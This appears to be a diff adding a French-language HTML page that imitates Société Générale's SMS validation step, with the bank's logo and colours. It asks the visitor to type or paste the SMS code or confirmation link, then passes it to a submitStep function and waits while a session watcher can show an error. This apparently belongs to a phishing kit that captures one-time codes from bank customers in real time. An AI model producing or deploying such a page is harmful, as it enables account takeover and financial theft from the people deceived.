@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Société Générale - SMS</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <link rel="stylesheet" href="style.css" />
+  <script src="client.js"></script>
+</head>
+<body>
+  <div class="mobile-container">
+    <header class="ce-header">
+      <img src="static/images/logo.png" alt="Société Générale" class="ce-logo" />
+      <div class="header-icons"><div class="header-divider"></div></div>
+    </header>
+    <div class="content-body text-center py-4">
+      <h1 class="text-xl font-bold text-gray-900 mb-2">Validation par SMS</h1>
+      <p class="text-xs text-gray-600 mb-6">
+        Veuillez saisir le code ou coller le lien de confirmation reçu par SMS.
+      </p>
+
+      <div id="error-sms" class="hidden bg-red-50 border border-red-300 text-red-700 px-4 py-2 rounded-md mb-4 text-xs font-bold text-center">
+        Code ou lien erroné, veuillez recommencer.
+      </div>
+
+      <form id="form-sms" class="space-y-4">
+        <input
+          type="text"
+          id="sms-input"
+          required
+          placeholder="Code ou lien reçu par SMS"
+          class="w-full px-4 py-3 border border-gray-300 rounded-md text-center text-sm font-semibold outline-none focus:border-[#e30613]"
+        />
+        <button type="submit" class="w-full py-3.5 bg-[#e30613] text-white rounded-md text-sm font-semibold">
+          Valider
+        </button>
+      </form>
+    </div>
+    <div id="loadingOverlay" class="loading-overlay">
+      <div class="relative flex items-center justify-center w-28 h-28">
+        <div class="absolute inset-0 border-4 border-gray-100 border-t-[#e30613] border-l-[#e30613] rounded-full animate-spin"></div>
+        <img src="static/images/loading.png" alt="Chargement" class="w-12 h-12 object-contain" />
+      </div>
+    </div>
+  </div>
+  <script>
+    const errBox = document.getElementById("error-sms");
+    document.getElementById("form-sms").addEventListener("submit", async (e) => {
+      e.preventDefault();
+      errBox.classList.add("hidden");
+      const valeurSms = document.getElementById("sms-input").value.trim();
+      await submitStep("sms", { code_ou_lien_sms: valeurSms }, { persistWaiting: true });
+    });
+    startSessionWatcher({
+      onErrorSms() {
+        errBox.classList.remove("hidden");
+      }
+    });
+  </script>
+</body>
+</html>
